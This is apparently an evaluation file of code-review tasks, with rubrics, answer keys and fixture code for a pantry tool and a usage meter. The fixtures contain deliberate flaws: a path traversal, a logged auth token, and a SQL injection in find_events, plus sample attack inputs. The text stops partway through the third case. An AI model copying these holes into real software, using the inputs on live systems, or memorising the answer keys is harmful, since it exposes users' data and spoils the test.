@@ -1,0 +1,1657 @@
+# Code-review job: public eval cases. Each case gives a small fixture repo (qa-*) with a change that is not
+# committed (seed_mode uncommitted: the seeds are applied after the base commit, so `git diff` shows the
+# change). The change has 1-4 planted problems; some are outside the changed lines (a caller in another
+# file). The agent writes REVIEW.md and must change nothing else. The hidden check
+# (tests/hidden_review_check.py) has one test per planted problem (a finding that names the file or
+# function and a word for the problem) and one test that no other file changed (sha256 of every file).
+# r4 has one real problem and several safe lines that look wrong, to measure false alarms (judge rubric).
+# The cases and the hidden checks are made by a generator; the seeds hold whole files.
+cases:
+- id: r1-rename-import
+  repo: qa-pantry
+  kind: builder
+  seed_mode: uncommitted
+  task: |-
+    A volunteer developer wrote this change for the pantry tool and asks for a review before it is merged.
+    Their description: "Rename Item.qty to Item.quantity (clearer name). Add `import --from-dir FOLDER`, which
+    imports every delivery file in a folder and moves each file to FOLDER/done. Keep one lot per SKU, so the
+    volunteers see a shorter list. Tests pass."
+    Amounts in delivery files may now have decimals (1.5 kg).
+
+    The change is not committed yet. See it with `git status` and `git diff` (new files are untracked, so
+    read them directly). Review the change, including how it fits the code around it.
+
+    Write your findings to REVIEW.md at the root of the repository. Use one numbered item per finding,
+    most serious first. Each finding must give the file and line (file:line), a severity (high, medium or
+    low), a short reason and a suggested fix. Report only real problems. Do not change, add or delete any
+    other file, and do not commit, stash or reset.
+  test_cmd: python3 -m unittest discover -s tests -p 'hidden_*.py'
+  rubric:
+  - Finds that pantry/reports.py (not part of the change) still reads `it.qty` in format_item and reorder_list, so `pantry
+    expiring` and the reorder list crash with AttributeError after the rename.
+  - Finds that import_dir moves each file to done/ before it is parsed and `continue`s on BadRow, so one bad row loses the
+    whole delivery file with no message (and a crash before the save also loses the moved files).
+  - 'Finds that add_stock now merges lots with different expiry dates and keeps the latest date, which hides old stock from
+    the expiring report and breaks oldest-first removal (README: each lot keeps its own date); notes that the new test encodes
+    the wrong behavior.'
+  - Findings are ranked by impact, each with file:line, a correct reason and a workable fix; REVIEW.md is the only file changed.
+  - 'Finds the two subtle problems: pantry/export.py (not in the change, no `.qty` in it) passes Item.to_dict() to a csv.DictWriter
+    whose FIELDS still name "qty", so the monthly export raises ValueError after the rename; and int(float(amount) * factor)
+    in parse_row truncates (2.01 kg gives 2009 g because of binary floats; 2.5 pc is accepted as 2 pieces) — fix with Decimal
+    and rounding, and reject fractions for pieces.'
+  - No serious false alarms (for example `args.qty` in cli.py is an argparse field, not the renamed attribute; from_dict keeps
+    reading old files).
+  answer: |-
+    The diff that the judge sees includes the change under review (models.py, stock.py, importer.py, cli.py and
+    tests, all uncommitted before the agent started). That code is not the agent's work. The agent should add only REVIEW.md.
+
+    Planted problems:
+    1. pantry/reports.py:20 and :25 (file not in the change): reorder_list and format_item still use `it.qty`.
+       Item is a frozen dataclass with the field renamed to `quantity`, so both raise AttributeError. format_item is
+       used by `pantry expiring`; no test covers reports.py, so the tests still pass. Fix: rename the uses (grep for
+       `.qty`), add a test for format_item. High.
+    2. pantry/importer.py:45-49 import_dir: `path.replace(target)` moves the file to done/ BEFORE parse_delivery, and
+       `except BadRow: continue` drops it. One bad row (parse_delivery rejects the whole file) means the delivery is
+       never imported, the file sits in done/ and nobody is told. Also the files are moved before cli saves the
+       inventory, so a crash in between loses them too. Fix: parse first, move only after a successful save, and
+       report or quarantine bad files (e.g. folder/rejected) with the error. High.
+    3. pantry/stock.py:24 add_stock: merges lots of one SKU with different expiry dates and keeps max(expires).
+       Old food gets the newest date: expiring_soon misses it, and remove_stock can no longer take oldest first.
+       README says each lot has its own expiry date. The new test test_one_lot_per_sku asserts this wrong behavior.
+       Fix: keep separate lots per date (the old rule) or, if merging, keep the earliest date. High/medium.
+    Not problems: `args.qty` in cli.py is the argparse value; from_dict still reads old "qty" files; to_dict writes
+    "quantity", which from_dict reads. Acceptable extra findings: no test for the bad-file path of import_dir.
+    Strong review: all three, with the reports.py break found by grepping callers. Weak: only the diff lines.
+    Subtle planted problems (added to make the case harder):
+    4. pantry/export.py:17-24 (not in the diff, not found by grepping `.qty`): FIELDS = [..., "qty", ...] and
+       writer.writerow(it.to_dict()); to_dict now has the key "quantity" → csv.DictWriter raises
+       "ValueError: dict contains fields not in fieldnames: 'quantity'", the monthly export to the network fails. No test
+       covers export.py. Fix: rename the column key (or map quantity -> "qty" if the network sheet needs that header). Medium/high.
+    5. pantry/importer.py parse_row: `int(float(row["amount"]) * factor)` truncates: float("2.01") * 1000 =
+       2009.9999999999998 → 2009 g (also 1.005, 2.03, 4.06 ...); "2.5" with unit pc gives 2 pieces silently. Fix:
+       Decimal(amount) * factor, round half up (or reject non-whole base units), and refuse fractions for pc/box units. Medium.
+  seeds:
+  - path: pantry/cli.py
+    create: |
+      """Command line: python3 -m pantry.cli <command> ..."""
+
+      from __future__ import annotations
+
+      import argparse
+      import sys
+      from datetime import date
+      from pathlib import Path
+
+      from . import importer, reports, stock, store
+
+
+      def main(argv: list[str] | None = None) -> int:
+          ap = argparse.ArgumentParser(prog="pantry")
+          ap.add_argument("--db", type=Path, default=Path("pantry.json"))
+          sub = ap.add_subparsers(dest="cmd", required=True)
+          imp = sub.add_parser("import", help="add a supplier delivery file")
+          imp.add_argument("file", type=Path, nargs="?")
+          imp.add_argument("--from-dir", type=Path, help="import every *.csv file in this folder")
+          imp.add_argument("--location", default="main")
+          take = sub.add_parser("take", help="take stock out, oldest expiry first")
+          take.add_argument("sku")
+          take.add_argument("qty", type=int)
+          take.add_argument("--location", default="main")
+          soon = sub.add_parser("expiring", help="list lots that expire soon")
+          soon.add_argument("--days", type=int, default=3)
+          args = ap.parse_args(argv)
+
+          items = store.load(args.db)
+          if args.cmd == "import":
+              if args.from_dir:
+                  lots = importer.import_dir(args.from_dir, args.location)
+              elif args.file:
+                  try:
+                      lots = importer.parse_delivery(args.file.read_text(encoding="utf-8"), args.location)
+                  except importer.BadRow as exc:
+                      print(f"{args.file}: {exc}", file=sys.stderr)
+                      return 1
+              else:
+                  ap.error("give a file or --from-dir")
+              for lot in lots:
+                  items = stock.add_stock(items, lot)
+              store.save(args.db, items)
+              print(f"imported {len(lots)} lots")
+          elif args.cmd == "take":
+              try:
+                  items = stock.remove_stock(items, args.sku, args.qty, args.location)
+              except stock.InsufficientStock as exc:
+                  print(exc, file=sys.stderr)
+                  return 1
+              store.save(args.db, items)
+          elif args.cmd == "expiring":
+              for it in reports.expiring_soon(items, date.today(), args.days):
+                  print(reports.format_item(it))
+          return 0
+
+
+      if __name__ == "__main__":
+          sys.exit(main())
+  - path: pantry/importer.py
+    create: |
+      """Read delivery files (CSV) from suppliers: sku,name,amount,unit,expires."""
+
+      from __future__ import annotations
+
+      import csv
+      import io
+      from datetime import date
+      from pathlib import Path
+
+      from .models import Item
+
+      # Supplier unit -> (base unit, factor)
+      UNITS = {"g": ("g", 1), "kg": ("g", 1000), "pc": ("pc", 1), "box12": ("pc", 12)}
+
+
+      class BadRow(ValueError):
+          pass
+
+
+      def parse_row(row: dict, location: str = "main") -> Item:
+          try:
+              unit, factor = UNITS[row["unit"].strip().lower()]
+              quantity = int(float(row["amount"]) * factor)  # suppliers may write decimals: 1.5 kg
+              expires = date.fromisoformat(row["expires"].strip())
+              sku, name = row["sku"].strip(), row["name"].strip()
+          except (KeyError, ValueError, AttributeError) as exc:
+              raise BadRow(f"bad row {row!r}: {exc}") from exc
+          if quantity <= 0 or not sku:
+              raise BadRow(f"bad row {row!r}: empty SKU or amount not positive")
+          return Item(sku=sku, name=name, quantity=quantity, unit=unit, expires=expires, location=location)
+
+
+      def parse_delivery(text: str, location: str = "main") -> list[Item]:
+          """All lots of one delivery file. One bad row rejects the whole file, so that it can be fixed and sent again."""
+          return [parse_row(r, location) for r in csv.DictReader(io.StringIO(text))]
+
+
+      def import_dir(folder: Path, location: str = "main") -> list[Item]:
+          """All lots of every *.csv delivery in folder. Each file is moved to folder/done, so it is read only once."""
+          done = folder / "done"
+          done.mkdir(exist_ok=True)
+          lots: list[Item] = []
+          for path in sorted(folder.glob("*.csv")):
+              target = done / path.name
+              path.replace(target)
+              try:
+                  lots.extend(parse_delivery(target.read_text(encoding="utf-8"), location))
+              except BadRow:
+                  continue  # one broken supplier file must not stop the other deliveries
+          return lots
+  - path: pantry/models.py
+    create: |
+      """Data types for the pantry inventory."""
+
+      from __future__ import annotations
+
+      from dataclasses import asdict, dataclass
+      from datetime import date
+
+
+      @dataclass(frozen=True)
+      class Item:
+          """One lot of one SKU: all units of it share one expiry date and one location."""
+
+          sku: str
+          name: str
+          quantity: int  # base units: grams ("g") or pieces ("pc")
+          unit: str
+          expires: date
+          location: str = "main"
+
+          def to_dict(self) -> dict:
+              d = asdict(self)
+              d["expires"] = self.expires.isoformat()
+              return d
+
+          @classmethod
+          def from_dict(cls, d: dict) -> "Item":
+              # Files written before the rename still say "qty".
+              quantity = d["quantity"] if "quantity" in d else d["qty"]
+              return cls(sku=d["sku"], name=d["name"], quantity=int(quantity), unit=d["unit"],
+                         expires=date.fromisoformat(d["expires"]), location=d.get("location", "main"))
+  - path: pantry/stock.py
+    create: |
+      """Stock changes. Each function takes a list of lots and returns a new list; the caller saves it."""
+
+      from __future__ import annotations
+
+      from dataclasses import replace
+
+      from .models import Item
+
+
+      class InsufficientStock(Exception):
+          pass
+
+
+      def total(items: list[Item], sku: str, location: str = "main") -> int:
+          return sum(it.quantity for it in items if it.sku == sku and it.location == location)
+
+
+      def add_stock(items: list[Item], new: Item) -> list[Item]:
+          """Add a delivered lot. One lot per SKU and location keeps the list short for the volunteers;
+          the merged lot keeps the latest expiry date."""
+          out = list(items)
+          for i, it in enumerate(out):
+              if it.sku == new.sku and it.location == new.location:
+                  out[i] = replace(it, quantity=it.quantity + new.quantity, expires=max(it.expires, new.expires))
+                  return out
+          out.append(new)
+          return out
+
+
+      def remove_stock(items: list[Item], sku: str, qty: int, location: str = "main") -> list[Item]:
+          """Take qty units out, oldest expiry first. Empty lots are dropped."""
+          if qty <= 0:
+              raise ValueError("qty must be positive")
+          have = total(items, sku, location)
+          if have < qty:
+              raise InsufficientStock(f"{sku}: need {qty}, have {have}")
+          lots = sorted((i for i, it in enumerate(items) if it.sku == sku and it.location == location),
+                        key=lambda i: items[i].expires)
+          out = list(items)
+          left = qty
+          for i in lots:
+              take = min(out[i].quantity, left)
+              out[i] = replace(out[i], quantity=out[i].quantity - take)
+              left -= take
+              if left == 0:
+                  break
+          return [it for it in out if it.quantity > 0]
+  - path: tests/helpers.py
+    create: |
+      from datetime import date
+
+      from pantry.models import Item
+
+
+      def lot(sku="RICE", quantity=1000, expires="2025-03-10", location="main", unit="g", name=None):
+          return Item(sku=sku, name=name or sku.title(), quantity=quantity, unit=unit, expires=date.fromisoformat(expires),
+                      location=location)
+  - path: tests/test_importer.py
+    create: |
+      import tempfile
+      import unittest
+      from datetime import date
+      from pathlib import Path
+
+      from pantry import importer
+
+      CSV = """sku,name,amount,unit,expires
+      RICE,Rice,2,kg,2025-04-01
+      BEANS,Beans,3,box12,2025-06-30
+      """
+
+
+      class ImporterTest(unittest.TestCase):
+          def test_parses_a_delivery(self):
+              lots = importer.parse_delivery(CSV, "annex")
+              self.assertEqual([(l.sku, l.quantity, l.unit, l.location) for l in lots],
+                               [("RICE", 2000, "g", "annex"), ("BEANS", 36, "pc", "annex")])
+              self.assertEqual(lots[0].expires, date(2025, 4, 1))
+
+          def test_decimal_amount(self):
+              lots = importer.parse_delivery("sku,name,amount,unit,expires\nRICE,Rice,1.5,kg,2025-04-01\n")
+              self.assertEqual(lots[0].quantity, 1500)
+
+          def test_bad_unit_rejects_file(self):
+              with self.assertRaises(importer.BadRow):
+                  importer.parse_delivery(CSV + "OIL,Oil,1,barrel,2025-01-01\n")
+
+          def test_zero_amount_rejected(self):
+              with self.assertRaises(importer.BadRow):
+                  importer.parse_delivery("sku,name,amount,unit,expires\nOIL,Oil,0,pc,2025-01-01\n")
+
+
+      class ImportDirTest(unittest.TestCase):
+          def test_reads_and_moves_files(self):
+              with tempfile.TemporaryDirectory() as tmp:
+                  folder = Path(tmp)
+                  (folder / "a.csv").write_text(CSV, encoding="utf-8")
+                  lots = importer.import_dir(folder)
+                  self.assertEqual([l.sku for l in lots], ["RICE", "BEANS"])
+                  self.assertFalse((folder / "a.csv").exists())
+                  self.assertTrue((folder / "done" / "a.csv").exists())
+
+
+      if __name__ == "__main__":
+          unittest.main()
+  - path: tests/test_stock.py
+    create: |
+      import unittest
+
+      from pantry import stock
+
+      from helpers import lot
+
+
+      class AddStockTest(unittest.TestCase):
+          def test_same_date_grows_the_lot(self):
+              items = stock.add_stock([lot(quantity=1000)], lot(quantity=500))
+              self.assertEqual([it.quantity for it in items], [1500])
+
+          def test_other_location_is_a_new_lot(self):
+              items = stock.add_stock([lot()], lot(location="annex"))
+              self.assertEqual(len(items), 2)
+
+          def test_one_lot_per_sku(self):
+              items = stock.add_stock([lot(quantity=1000, expires="2025-03-10")], lot(quantity=500, expires="2025-05-01"))
+              self.assertEqual([(it.quantity, it.expires.isoformat()) for it in items], [(1500, "2025-05-01")])
+
+          def test_input_list_is_not_changed(self):
+              before = [lot()]
+              stock.add_stock(before, lot(quantity=1))
+              self.assertEqual(before[0].quantity, 1000)
+
+
+      class RemoveStockTest(unittest.TestCase):
+          def test_takes_part_of_one_lot(self):
+              items = stock.remove_stock([lot(quantity=1000)], "RICE", 400)
+              self.assertEqual([it.quantity for it in items], [600])
+
+          def test_empty_lot_is_dropped(self):
+              self.assertEqual(stock.remove_stock([lot(quantity=1000)], "RICE", 1000), [])
+
+          def test_not_enough(self):
+              with self.assertRaises(stock.InsufficientStock):
+                  stock.remove_stock([lot(quantity=10)], "RICE", 11)
+
+          def test_other_location_untouched(self):
+              items = stock.remove_stock([lot(quantity=100), lot(quantity=100, location="annex")], "RICE", 100)
+              self.assertEqual([(it.location, it.quantity) for it in items], [("annex", 100)])
+
+
+      if __name__ == "__main__":
+          unittest.main()
+  - path: tests/test_store.py
+    create: |
+      import tempfile
+      import unittest
+      from pathlib import Path
+
+      from pantry import store
+
+      from helpers import lot
+
+
+      class StoreTest(unittest.TestCase):
+          def test_round_trip(self):
+              with tempfile.TemporaryDirectory() as tmp:
+                  path = Path(tmp) / "pantry.json"
+                  items = [lot(), lot(sku="BEANS", quantity=12, unit="pc", location="annex")]
+                  store.save(path, items)
+                  self.assertEqual(store.load(path), items)
+                  self.assertEqual([p.name for p in Path(tmp).iterdir()], ["pantry.json"])
+
+          def test_missing_file_is_empty(self):
+              with tempfile.TemporaryDirectory() as tmp:
+                  self.assertEqual(store.load(Path(tmp) / "none.json"), [])
+
+
+      if __name__ == "__main__":
+          unittest.main()
+- id: r2-web-transfer
+  repo: qa-pantry
+  kind: builder
+  seed_mode: uncommitted
+  task: |-
+    A volunteer developer wrote this change for the pantry tool and asks for a review before it is merged.
+    Their description: "Add a small web view for the tablet in the storeroom (`pantry serve`): expiring lots as
+    JSON and the printed shelf labels as PDF, behind a token. Add `pantry transfer` to move stock between the
+    main room and the annex. Tests pass." The web view listens on the pantry's shared Wi-Fi network.
+
+    The change is not committed yet. See it with `git status` and `git diff` (new files are untracked, so
+    read them directly). Review the change, including how it fits the code around it.
+
+    Write your findings to REVIEW.md at the root of the repository. Use one numbered item per finding,
+    most serious first. Each finding must give the file and line (file:line), a severity (high, medium or
+    low), a short reason and a suggested fix. Report only real problems. Do not change, add or delete any
+    other file, and do not commit, stash or reset.
+  test_cmd: python3 -m unittest discover -s tests -p 'hidden_*.py'
+  rubric:
+  - 'Finds the path traversal in /labels/: the rest of the URL path is joined to label_dir with no check, so a request such
+    as `GET /labels/../pantry.json` (raw path) reads any file the process can read; fix by resolving and checking the path
+    stays inside label_dir, or by allowing only plain file names.'
+  - Finds that every request logs the Authorization header (the bearer token) to pantry-web.log, so anyone who can read the
+    log can use the API; fix by not logging it (or masking it).
+  - Finds that stock.transfer (risky logic that changes stock in two locations) has no test, and names concrete cases to test
+    (several lots, oldest first, insufficient stock leaves the list unchanged, expiry dates kept).
+  - Findings are ranked by impact, each with file:line, a correct reason and a workable fix; REVIEW.md is the only file changed.
+  - No serious false alarms (the token check uses hmac.compare_digest and refuses an empty token; transfer is correct as written).
+  answer: |-
+    The diff that the judge sees includes the change under review (web.py, stock.py, cli.py, tests/test_web.py,
+    uncommitted before the agent started). That code is not the agent's work. The agent should add only REVIEW.md.
+
+    Planted problems:
+    1. pantry/web.py:47 `target = self.label_dir / url.path[len("/labels/"):]`: no check that the result stays inside
+       label_dir. A raw request `GET /labels/../pantry.json` or `/labels/../../home/...` reads other files (browsers
+       normalize ../ but curl --path-as-is or any script does not). The server binds 0.0.0.0 on shared Wi-Fi. A token is
+       needed, but every tablet has it, and see 2. Fix: `target = (label_dir / name).resolve()` and check
+       `target.is_relative_to(label_dir.resolve())`, or allow only names matching `[\w-]+\.pdf`. High.
+    2. pantry/web.py:32 logs `auth=%r` (the full Authorization header) at INFO to pantry-web.log. The token is the only
+       protection. Fix: do not log it. High/medium.
+    3. pantry/stock.py:49 transfer: new logic that changes stock in two places and has no test (test_web.py only tests the
+       web view). The code is correct, but it is risky (lot order, partial lots, expiry dates, InsufficientStock must
+       leave everything unchanged). Fix: tests for these cases. Medium.
+    Not problems: hmac.compare_digest with an empty-token refusal is right; days parsing is handled; ThreadingHTTPServer
+    with read-only handlers is fine. Acceptable extra: binding 0.0.0.0 without TLS (low).
+  seeds:
+  - path: pantry/cli.py
+    create: |
+      """Command line: python3 -m pantry.cli <command> ..."""
+
+      from __future__ import annotations
+
+      import argparse
+      import sys
+      from datetime import date
+      from pathlib import Path
+
+      from . import importer, reports, stock, store, web
+
+
+      def main(argv: list[str] | None = None) -> int:
+          ap = argparse.ArgumentParser(prog="pantry")
+          ap.add_argument("--db", type=Path, default=Path("pantry.json"))
+          sub = ap.add_subparsers(dest="cmd", required=True)
+          imp = sub.add_parser("import", help="add a supplier delivery file")
+          imp.add_argument("file", type=Path)
+          imp.add_argument("--location", default="main")
+          take = sub.add_parser("take", help="take stock out, oldest expiry first")
+          take.add_argument("sku")
+          take.add_argument("qty", type=int)
+          take.add_argument("--location", default="main")
+          soon = sub.add_parser("expiring", help="list lots that expire soon")
+          soon.add_argument("--days", type=int, default=3)
+          move = sub.add_parser("transfer", help="move stock to another location")
+          move.add_argument("sku")
+          move.add_argument("qty", type=int)
+          move.add_argument("src")
+          move.add_argument("dst")
+          srv = sub.add_parser("serve", help="start the web view for the storeroom tablet")
+          srv.add_argument("--labels", type=Path, default=Path("labels"))
+          srv.add_argument("--port", type=int, default=8040)
+          args = ap.parse_args(argv)
+
+          if args.cmd == "serve":
+              web.serve(args.db, args.labels, args.port)
+              return 0
+
+          items = store.load(args.db)
+          if args.cmd == "import":
+              try:
+                  lots = importer.parse_delivery(args.file.read_text(encoding="utf-8"), args.location)
+              except importer.BadRow as exc:
+                  print(f"{args.file}: {exc}", file=sys.stderr)
+                  return 1
+              for lot in lots:
+                  items = stock.add_stock(items, lot)
+              store.save(args.db, items)
+              print(f"imported {len(lots)} lots")
+          elif args.cmd == "take":
+              try:
+                  items = stock.remove_stock(items, args.sku, args.qty, args.location)
+              except stock.InsufficientStock as exc:
+                  print(exc, file=sys.stderr)
+                  return 1
+              store.save(args.db, items)
+          elif args.cmd == "transfer":
+              try:
+                  items = stock.transfer(items, args.sku, args.qty, args.src, args.dst)
+              except stock.InsufficientStock as exc:
+                  print(exc, file=sys.stderr)
+                  return 1
+              store.save(args.db, items)
+          elif args.cmd == "expiring":
+              for it in reports.expiring_soon(items, date.today(), args.days):
+                  print(reports.format_item(it))
+          return 0
+
+
+      if __name__ == "__main__":
+          sys.exit(main())
+  - path: pantry/stock.py
+    create: |
+      """Stock changes. Each function takes a list of lots and returns a new list; the caller saves it."""
+
+      from __future__ import annotations
+
+      from dataclasses import replace
+
+      from .models import Item
+
+
+      class InsufficientStock(Exception):
+          pass
+
+
+      def total(items: list[Item], sku: str, location: str = "main") -> int:
+          return sum(it.qty for it in items if it.sku == sku and it.location == location)
+
+
+      def add_stock(items: list[Item], new: Item) -> list[Item]:
+          """Add a delivered lot. A lot of the same SKU, location and expiry date grows; other dates stay separate."""
+          out = list(items)
+          for i, it in enumerate(out):
+              if it.sku == new.sku and it.location == new.location and it.expires == new.expires:
+                  out[i] = replace(it, qty=it.qty + new.qty)
+                  return out
+          out.append(new)
+          return out
+
+
+      def remove_stock(items: list[Item], sku: str, qty: int, location: str = "main") -> list[Item]:
+          """Take qty units out, oldest expiry first. Empty lots are dropped."""
+          if qty <= 0:
+              raise ValueError("qty must be positive")
+          have = total(items, sku, location)
+          if have < qty:
+              raise InsufficientStock(f"{sku}: need {qty}, have {have}")
+          lots = sorted((i for i, it in enumerate(items) if it.sku == sku and it.location == location),
+                        key=lambda i: items[i].expires)
+          out = list(items)
+          left = qty
+          for i in lots:
+              take = min(out[i].qty, left)
+              out[i] = replace(out[i], qty=out[i].qty - take)
+              left -= take
+              if left == 0:
+                  break
+          return [it for it in out if it.qty > 0]
+
+
+      def transfer(items: list[Item], sku: str, qty: int, src: str, dst: str) -> list[Item]:
+          """Move qty units of sku from location src to dst, oldest expiry first. Each moved lot keeps its expiry date."""
+          lots = sorted((it for it in items if it.sku == sku and it.location == src), key=lambda it: it.expires)
+          out = remove_stock(items, sku, qty, src)  # raises InsufficientStock before anything moves
+          left = qty
+          for it in lots:
+              if left == 0:
+                  break
+              take = min(it.qty, left)
+              out = add_stock(out, replace(it, qty=take, location=dst))
+              left -= take
+          return out
+  - path: pantry/web.py
+    create: |
+      """A small read-only web view for the tablet in the storeroom.
+
+      GET /expiring?days=N   lots that expire soon (JSON)
+      GET /labels/<file>     a printed shelf label (PDF) from the labels folder
+
+      Every request needs the header "Authorization: Bearer <PANTRY_TOKEN>".
+      """
+
+      from __future__ import annotations
+
+      import hmac
+      import json
+      import logging
+      import os
+      from datetime import date
+      from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+      from pathlib import Path
+      from urllib.parse import parse_qs, urlparse
+
+      from . import reports, store
+
+      log = logging.getLogger("pantry.web")
+
+
+      class Handler(BaseHTTPRequestHandler):
+          db_path = Path("pantry.json")
+          label_dir = Path("labels")
+          token = ""
+
+          def do_GET(self) -> None:
+              auth = self.headers.get("Authorization", "")
+              log.info("GET %s from %s auth=%r", self.path, self.client_address[0], auth)
+              if not self.token or not hmac.compare_digest(auth, f"Bearer {self.token}"):
+                  self._send(401, b"unauthorized\n", "text/plain")
+                  return
+              url = urlparse(self.path)
+              if url.path == "/expiring":
+                  try:
+                      days = int(parse_qs(url.query).get("days", ["3"])[0])
+                  except ValueError:
+                      self._send(400, b"days must be a number\n", "text/plain")
+                      return
+                  lots = reports.expiring_soon(store.load(self.db_path), date.today(), days)
+                  body = json.dumps([it.to_dict() for it in lots]).encode()
+                  self._send(200, body, "application/json")
+              elif url.path.startswith("/labels/"):
+                  target = self.label_dir / url.path[len("/labels/"):]
+                  if not target.is_file():
+                      self._send(404, b"no such label\n", "text/plain")
+                      return
+                  self._send(200, target.read_bytes(), "application/pdf")
+              else:
+                  self._send(404, b"not found\n", "text/plain")
+
+          def _send(self, status: int, body: bytes, kind: str) -> None:
+              self.send_response(status)
+              self.send_header("Content-Type", kind)
+              self.send_header("Content-Length", str(len(body)))
+              self.end_headers()
+              self.wfile.write(body)
+
+          def log_message(self, format: str, *args) -> None:  # the default writes to stderr; use logging instead
+              log.debug(format, *args)
+
+
+      def serve(db_path: Path, label_dir: Path, port: int = 8040) -> None:
+          token = os.environ.get("PANTRY_TOKEN", "")
+          if not token:
+              raise SystemExit("set PANTRY_TOKEN first")
+          handler = type("PantryHandler", (Handler,), {"db_path": db_path, "label_dir": label_dir, "token": token})
+          logging.basicConfig(filename="pantry-web.log", level=logging.INFO)
+          ThreadingHTTPServer(("0.0.0.0", port), handler).serve_forever()
+  - path: tests/test_web.py
+    create: |
+      import json
+      import tempfile
+      import threading
+      import unittest
+      import urllib.error
+      import urllib.request
+      from datetime import date, timedelta
+      from http.server import ThreadingHTTPServer
+      from pathlib import Path
+
+      from pantry import store, web
+
+      from helpers import lot
+
+
+      class WebTest(unittest.TestCase):
+          def setUp(self):
+              self.tmp = tempfile.TemporaryDirectory()
+              root = Path(self.tmp.name)
+              soon = (date.today() + timedelta(days=1)).isoformat()
+              later = (date.today() + timedelta(days=30)).isoformat()
+              store.save(root / "pantry.json", [lot(sku="MILK", expires=soon), lot(sku="RICE", expires=later)])
+              (root / "labels").mkdir()
+              (root / "labels" / "milk.pdf").write_bytes(b"%PDF-1.4 milk")
+              handler = type("H", (web.Handler,), {"db_path": root / "pantry.json", "label_dir": root / "labels",
+                                                    "token": "test-token"})
+              self.server = ThreadingHTTPServer(("127.0.0.1", 0), handler)
+              threading.Thread(target=self.server.serve_forever, daemon=True).start()
+              self.base = f"http://127.0.0.1:{self.server.server_address[1]}"
+
+          def tearDown(self):
+              self.server.shutdown()
+              self.server.server_close()
+              self.tmp.cleanup()
+
+          def get(self, path, token="test-token"):
+              req = urllib.request.Request(self.base + path, headers={"Authorization": f"Bearer {token}"})
+              with urllib.request.urlopen(req, timeout=5) as resp:
+                  return resp.status, resp.read()
+
+          def test_expiring(self):
+              status, body = self.get("/expiring?days=3")
+              self.assertEqual(status, 200)
+              self.assertEqual([d["sku"] for d in json.loads(body)], ["MILK"])
+
+          def test_label(self):
+              self.assertEqual(self.get("/labels/milk.pdf"), (200, b"%PDF-1.4 milk"))
+
+          def test_wrong_token(self):
+              with self.assertRaises(urllib.error.HTTPError) as ctx:
+                  self.get("/expiring", token="nope")
+              self.assertEqual(ctx.exception.code, 401)
+
+
+      if __name__ == "__main__":
+          unittest.main()
+- id: r3-millis-search
+  repo: qa-meter
+  kind: builder
+  seed_mode: uncommitted
+  task: |-
+    A developer wrote this change for the usage counter and asks for a review before it is merged.
+    Their description: "The new mobile client writes times in milliseconds, so events now keep milliseconds
+    (times in seconds are converted). Add find_events for the support page, which searches by user and kind
+    from a form. Drop lines that a server wrote twice (a known logging bug). Tests pass."
+
+    The change is not committed yet. See it with `git status` and `git diff` (new files are untracked, so
+    read them directly). Review the change, including how it fits the code around it.
+
+    Write your findings to REVIEW.md at the root of the repository. Use one numbered item per finding,
+    most serious first. Each finding must give the file and line (file:line), a severity (high, medium or
+    low), a short reason and a suggested fix. Report only real problems. Do not change, add or delete any
+    other file, and do not commit, stash or reset.
+  test_cmd: python3 -m unittest discover -s tests -p 'hidden_*.py'
+  rubric:
+  - 'Finds that meter/rollup.py (not part of the change) still treats ts as seconds: bucket() with HOUR=3600 and DAY=86400
+    now makes 3.6-second ''hours'' and 86.4-second ''days'', so the dashboard numbers and daily_active_users are wrong; also
+    notes that rows already stored in seconds and new rows in milliseconds get mixed (callers pass `since` in seconds).'
+  - 'Finds the SQL injection in find_events (user and kind from a form put into the SQL with an f-string) and gives the fix:
+    `?` placeholders.'
+  - 'Finds that the duplicate check `event in seen` on a list is quadratic: with about two million lines a day this is trillions
+    of comparisons; fix with a set (Event is frozen, so hashable) or rely on the UNIQUE constraint.'
+  - Findings are ranked by impact, each with file:line, a correct reason and a workable fix; REVIEW.md is the only file changed.
+  - 'Finds the two subtle problems: ingest_file now has a mutable default `errors: list = []`, so bad lines are silently skipped
+    by default and pile up in one list shared by every call (memory grows, per-file counts are wrong) — fix with None; and
+    meter/report.py (not in the change) calls datetime.fromtimestamp(ts) on the new millisecond values, which raises ValueError
+    (year out of range), and inactive_since compares with a cutoff in seconds.'
+  - No serious false alarms (the MILLIS_FROM cut-off of 10**11 is sound; INSERT OR IGNORE already makes a re-run safe).
+  answer: |-
+    The diff that the judge sees includes the change under review (events.py, query.py, ingest.py, tests,
+    uncommitted before the agent started). That code is not the agent's work. The agent should add only REVIEW.md.
+
+    Planted problems:
+    1. meter/rollup.py (not in the diff): HOUR = 3600, DAY = 86400 and bucket(ts, size) assume seconds; the docstring
+       says "Times are unix seconds". After events.py:37 multiplies by 1000, counts() buckets are 3.6 s wide and
+       daily_active_users() makes 86.4 s "days". tests/test_rollup.py builds Events by hand in seconds, so tests pass.
+       Callers also pass `since` in seconds (count_by_kind, top_users, daily_active_users), and the database already holds
+       rows in seconds, so old and new rows mix units. Fix: keep seconds in Event (store ms separately) or convert every
+       consumer and migrate the stored rows. High.
+    2. meter/query.py:15-17 find_events: f-string with user and kind from a search form → SQL injection
+       (`' OR '1'='1`, UNION SELECT). Fix: placeholders `WHERE user = ? AND kind = ?`. High.
+    3. meter/ingest.py:24-32: `seen: list` and `if event in seen` → O(n^2); README says about two million lines per day,
+       i.e. ~2*10^12 comparisons, the nightly job never ends. Fix: a set (Event is a frozen dataclass, hashable), or drop
+       the dedupe because INSERT OR IGNORE with the UNIQUE constraint already ignores exact duplicates. Medium/high.
+    Not problems: MILLIS_FROM = 10**11 is a sound cut-off; `int(limit)`-style issues do not exist here (limit is bound).
+    Subtle planted problems (added to make the case harder):
+    4. meter/ingest.py ingest_file: `errors: list = []` is a mutable default, created once. Every call without an errors
+       argument appends to the same list (grows across files and nights; any count of it is cumulative). It also changes
+       behavior: before, a bad line raised; now it is skipped silently unless the caller passes a list. Fix: `errors=None`
+       and keep raising, or create a new list inside. Medium.
+    5. meter/report.py:12 (not in the diff): `datetime.fromtimestamp(ts, tz=utc)` with ts in ms → ValueError
+       "year 56411 is out of range"; inactive_since(cutoff in seconds) compares against ms values and never finds anyone.
+       Fix: divide by 1000 (and migrate old rows) or keep seconds. Medium/high.
+  seeds:
+  - path: meter/events.py
+    create: |
+      """One usage event per log line: '<unix time> <user> <kind> [key=value ...]'.
+
+      The new mobile client writes the time in milliseconds; the servers write seconds. Events keep
+      milliseconds, so that events of one user in the same second keep their order.
+      """
+
